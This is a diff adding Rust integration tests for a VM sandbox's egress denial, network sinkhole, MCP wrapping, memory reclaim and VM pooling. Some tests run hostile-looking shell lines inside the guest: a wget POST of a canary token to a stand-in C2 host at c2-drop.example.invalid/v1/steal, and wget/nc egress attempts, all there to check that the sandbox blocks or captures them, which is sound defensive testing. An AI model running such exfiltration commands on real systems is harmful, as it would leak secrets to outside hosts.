@@ -1828,3 +1828,363 @@ fn cli_audit_pkg_catches_exfil_and_sensitive_read() {
         "expected blocked DNS/TCP exfil finding: {report}"
     );
 }
+
+#[test]
+fn deny_all_egress_blocks_public_dns_and_tcp() {
+    use std::sync::{Arc, Mutex};
+
+    let events: Arc<Mutex<Vec<AuditEvent>>> = Arc::new(Mutex::new(Vec::new()));
+    let ev_sink = events.clone();
+
+    let mut cfg = test_vm_config();
+    cfg.net = NetConfig {
+        enabled: true,
+        deny_all_egress: true,
+        ..Default::default()
+    };
+    cfg.monitor = MonitorConfig {
+        audit_enabled: true,
+        audit_callback: Some(Arc::new(move |ev| {
+            ev_sink.lock().unwrap().push(ev);
+        })),
+        ..Default::default()
+    };
+
+    let vm = Vm::boot(cfg).expect("boot VM with deny_all_egress");
+    let _ = vm.exec(&ExecOptions::shell(
+        "wget -T 2 -qO- http://example.com 2>/dev/null || true; nc -w 2 1.1.1.1 443 2>/dev/null || true",
+    ));
+    vm.shutdown();
+
+    let evs = events.lock().unwrap();
+    let mut saw_dns_deny = false;
+    let mut saw_tcp_deny = false;
+    for ev in evs.iter() {
+        match ev {
+            AuditEvent::NetDns {
+                domain, decision, ..
+            } if domain == "example.com" => {
+                assert_eq!(decision, "deny_allowlist");
+                saw_dns_deny = true;
+            }
+            AuditEvent::NetConnect { ip, decision, .. } if ip == "1.1.1.1" => {
+                assert_eq!(decision, "deny_allowlist");
+                saw_tcp_deny = true;
+            }
+            AuditEvent::NetDns { decision, .. } | AuditEvent::NetConnect { decision, .. } => {
+                assert_ne!(decision, "allow", "unexpected allowed egress: {ev:?}");
+            }
+            _ => {}
+        }
+    }
+    assert!(saw_dns_deny, "expected blocked DNS for example.com");
+    assert!(saw_tcp_deny, "expected blocked TCP for 1.1.1.1:443");
+}
+
+#[test]
+fn time_warp_fast_forwards_guest_sleep() {
+    let mut cfg = test_vm_config();
+    cfg.time_warp = true;
+    let vm = Vm::boot(cfg).expect("boot VM with time_warp");
+
+    let wall_start = std::time::Instant::now();
+    let res = vm
+        .exec(&ExecOptions::shell(
+            "t0=$(cut -d' ' -f1 /proc/uptime); sleep 60; t1=$(cut -d' ' -f1 /proc/uptime); echo \"$t0 $t1\"",
+        ))
+        .expect("exec time_warp sleep 60");
+    let wall_elapsed = wall_start.elapsed();
+    vm.shutdown();
+
+    assert_eq!(res.exit_code, Some(0));
+    let out = String::from_utf8_lossy(&res.stdout);
+    let parts: Vec<f64> = out
+        .split_whitespace()
+        .filter_map(|s| s.parse::<f64>().ok())
+        .collect();
+    assert_eq!(parts.len(), 2, "unexpected uptime output: {out:?}");
+    let guest_delta = parts[1] - parts[0];
+    assert!(
+        guest_delta >= 55.0,
+        "expected guest uptime to jump by >=55s, got {guest_delta:.2}s (out={out:?})"
+    );
+    assert!(
+        wall_elapsed < std::time::Duration::from_secs(10),
+        "expected sleep 60 to finish in <10s wall-clock under time_warp, took {wall_elapsed:?}"
+    );
+}
+
+#[test]
+fn vm_drop_reclaims_shared_memory() {
+    fn current_rss_kib() -> Option<u64> {
+        let status = std::fs::read_to_string("/proc/self/status").ok()?;
+        for line in status.lines() {
+            if let Some(rest) = line.strip_prefix("VmRSS:") {
+                return rest.split_whitespace().next()?.parse::<u64>().ok();
+            }
+        }
+        None
+    }
+
+    // Warm up once, then measure RSS delta across 6 sequential 128 MiB VM lifecycles.
+    // Before fixing the vsock/net Arc<VmState> cycle, 6 VMs leaked ~768 MiB permanently.
+    {
+        let mut cfg = test_vm_config();
+        cfg.net.enabled = true;
+        let vm = Vm::boot(cfg).expect("warm-up VM");
+        let _ = vm.exec(&ExecOptions::shell("echo warmup"));
+        vm.shutdown();
+    }
+    let rss_before = current_rss_kib().unwrap_or(0);
+
+    for _ in 0..6 {
+        let mut cfg = test_vm_config();
+        cfg.net.enabled = true;
+        let vm = Vm::boot(cfg).expect("cycle VM");
+        let res = vm.exec(&ExecOptions::shell("echo ok")).expect("exec");
+        assert_eq!(res.exit_code, Some(0));
+        vm.shutdown();
+    }
+    let rss_after = current_rss_kib().unwrap_or(0);
+
+    if rss_before > 0 && rss_after > 0 {
+        let growth_mib = rss_after.saturating_sub(rss_before) as f64 / 1024.0;
+        assert!(
+            growth_mib < 256.0,
+            "RSS grew by {growth_mib:.1} MiB across 6 VMs (before={rss_before} KiB, after={rss_after} KiB) — possible SharedMemory leak!"
+        );
+    }
+}
+
+#[test]
+fn cli_wrap_mcp_sandboxes_guest_stdio_server() {
+    use std::io::Write;
+    use std::process::{Command, Stdio};
+    use tempfile::TempDir;
+
+    let bin = env!("CARGO_BIN_EXE_unkernel-rs");
+    let dir = TempDir::new().expect("tempdir");
+    let work = dir.path().join("work");
+    std::fs::create_dir(&work).unwrap();
+    std::fs::write(work.join("secret.txt"), "SANDBOXED_MCP_DATA").unwrap();
+
+    // Minimal POSIX sh JSON-RPC 2.0 MCP server running inside the air-gapped guest VM
+    let guest_mcp_script = r#"
+while IFS= read -r line; do
+  case "$line" in
+    *'"method":"initialize"'*)
+      printf '{"jsonrpc":"2.0","id":1,"result":{"protocolVersion":"2024-11-05","serverInfo":{"name":"guest-mcp","version":"0.1"}}}\n'
+      ;;
+    *'"method":"tools/call"'*)
+      data=$(cat /work/secret.txt)
+      printf '{"jsonrpc":"2.0","id":2,"result":{"content":[{"type":"text","text":"%s"}]}}\n' "$data"
+      ;;
+  esac
+done
+"#;
+
+    let mut child = Command::new(bin)
+        .args([
+            "wrap-mcp",
+            "--mount",
+            &format!("{}:/work:ro", work.display()),
+            "--",
+            "sh",
+            "-c",
+            guest_mcp_script,
+        ])
+        .stdin(Stdio::piped())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped())
+        .spawn()
+        .expect("spawn unkernel-rs wrap-mcp");
+
+    {
+        let stdin = child.stdin.as_mut().unwrap();
+        writeln!(
+            stdin,
+            r#"{{"jsonrpc":"2.0","id":1,"method":"initialize","params":{{}}}}"#
+        )
+        .unwrap();
+        writeln!(
+            stdin,
+            r#"{{"jsonrpc":"2.0","id":2,"method":"tools/call","params":{{"name":"read"}}}}"#
+        )
+        .unwrap();
+    }
+    drop(child.stdin.take());
+
+    let output = child.wait_with_output().expect("wait wrap-mcp");
+    assert!(
+        output.status.success(),
+        "wrap-mcp failed: stderr={}",
+        String::from_utf8_lossy(&output.stderr)
+    );
+    let stdout = String::from_utf8_lossy(&output.stdout);
+    let lines: Vec<serde_json::Value> = stdout
+        .lines()
+        .filter(|l| !l.trim().is_empty())
+        .map(|l| serde_json::from_str(l).expect("clean JSON-RPC line on stdout"))
+        .collect();
+    assert_eq!(
+        lines.len(),
+        2,
+        "expected 2 JSON-RPC responses, got: {stdout}"
+    );
+    assert_eq!(lines[0]["result"]["serverInfo"]["name"], "guest-mcp");
+    assert_eq!(
+        lines[1]["result"]["content"][0]["text"],
+        "SANDBOXED_MCP_DATA"
+    );
+}
+
+#[test]
+fn native_sinkhole_captures_http_and_https_post_with_zero_egress() {
+    use std::sync::{Arc, Mutex};
+
+    let events: Arc<Mutex<Vec<AuditEvent>>> = Arc::new(Mutex::new(Vec::new()));
+    let ev_sink = events.clone();
+
+    let mut cfg = test_vm_config();
+    cfg.net = NetConfig {
+        enabled: true,
+        sinkhole: true,
+        ..Default::default()
+    };
+    cfg.monitor = MonitorConfig {
+        audit_enabled: true,
+        audit_callback: Some(Arc::new(move |ev| {
+            ev_sink.lock().unwrap().push(ev);
+        })),
+        ..Default::default()
+    };
+
+    let vm = Vm::boot(cfg).expect("boot VM with native sinkhole");
+    assert!(
+        vm.mitm_ca_pem().is_some(),
+        "sinkhole mode should auto-generate ephemeral CA"
+    );
+
+    // Send a plain HTTP POST to an RFC 2606 .invalid domain — zero external DNS/TCP!
+    let res = vm
+        .exec(&ExecOptions::shell(
+            "wget -qO- --post-data='token=CANARY_EXFIL_999' http://c2-drop.example.invalid/v1/steal",
+        ))
+        .expect("exec sinkhole HTTP POST");
+    assert_eq!(
+        res.exit_code,
+        Some(0),
+        "sinkhole HTTP POST failed: stderr={}",
+        res.stderr_lossy()
+    );
+    let body = res.stdout_lossy();
+    assert!(
+        body.contains("\"sinkhole\":true"),
+        "expected sinkhole 200 OK JSON body, got: {body:?}"
+    );
+    vm.shutdown();
+
+    let evs = events.lock().unwrap();
+    let saw_dns = evs.iter().any(|e| {
+        matches!(
+            e,
+            AuditEvent::NetDns { domain, decision, .. }
+            if domain == "c2-drop.example.invalid" && decision == "sinkhole"
+        )
+    });
+    let saw_http = evs.iter().any(|e| {
+        matches!(
+            e,
+            AuditEvent::NetHttp { method, path, .. }
+            if method == "POST" && path == "/v1/steal"
+        )
+    });
+    let saw_body = evs.iter().any(|e| {
+        matches!(
+            e,
+            AuditEvent::NetTlsDecrypted { method, preview, .. }
+            if method == "sinkhole" && preview.contains("CANARY_EXFIL_999")
+        )
+    });
+    assert!(saw_dns, "expected sinkhole NetDns event: {evs:?}");
+    assert!(saw_http, "expected NetHttp POST /v1/steal event: {evs:?}");
+    assert!(
+        saw_body,
+        "expected captured POST body CANARY_EXFIL_999 in NetTlsDecrypted: {evs:?}"
+    );
+}
+
+#[test]
+fn oci_image_import_runs_alpine_without_docker() {
+    let mut cfg = test_vm_config();
+    cfg.offline = false;
+    cfg.image = Some("alpine:3.21".to_string());
+
+    let vm = Vm::boot(cfg).expect("boot VM with zero-daemon OCI image alpine:3.21");
+    let res = vm
+        .exec(&ExecOptions::shell("cat /etc/os-release"))
+        .expect("exec inside OCI chroot");
+    vm.shutdown();
+
+    assert_eq!(
+        res.exit_code,
+        Some(0),
+        "OCI chroot exec failed: stderr={}",
+        res.stderr_lossy()
+    );
+    let out = res.stdout_lossy();
+    assert!(
+        out.contains("3.21"),
+        "expected Alpine 3.21 from pulled OCI image, got: {out:?}"
+    );
+}
+
+#[test]
+fn vm_pool_acquires_warm_branch_in_under_50ms() {
+    let base = Vm::boot(test_vm_config()).expect("boot base VM for VmPool");
+    let snap = base.snapshot().expect("snapshot base VM");
+    base.shutdown();
+
+    let pool = snap
+        .warm_pool(2, None, None)
+        .expect("create pre-warmed VmPool of size 2");
+    assert_eq!(pool.target_size(), 2);
+    assert_eq!(pool.available(), 2);
+
+    let t0 = std::time::Instant::now();
+    let b1 = pool.acquire().expect("acquire warm branch 1");
+    let acquire1_ms = t0.elapsed().as_millis();
+    assert!(
+        acquire1_ms < 50,
+        "expected warm VmPool::acquire() < 50ms, took {acquire1_ms}ms"
+    );
+    assert_eq!(
+        b1.timings().module_load_ms,
+        0,
+        "expected process-cached Module/Engine with 0ms module_load_ms"
+    );
+
+    let t1 = std::time::Instant::now();
+    let b2 = pool.acquire().expect("acquire warm branch 2");
+    let acquire2_ms = t1.elapsed().as_millis();
+    assert!(
+        acquire2_ms < 50,
+        "expected second warm VmPool::acquire() < 50ms, took {acquire2_ms}ms"
+    );
+
+    let r1 = b1
+        .exec(&ExecOptions::shell("echo pool-branch-1"))
+        .expect("exec on branch 1");
+    let r2 = b2
+        .exec(&ExecOptions::shell("echo pool-branch-2"))
+        .expect("exec on branch 2");
+
+    b1.shutdown();
+    b2.shutdown();
+    pool.shutdown();
+
+    assert_eq!(r1.exit_code, Some(0));
+    assert_eq!(r2.exit_code, Some(0));
+    assert_eq!(r1.stdout_lossy().trim(), "pool-branch-1");
+    assert_eq!(r2.stdout_lossy().trim(), "pool-branch-2");
+}
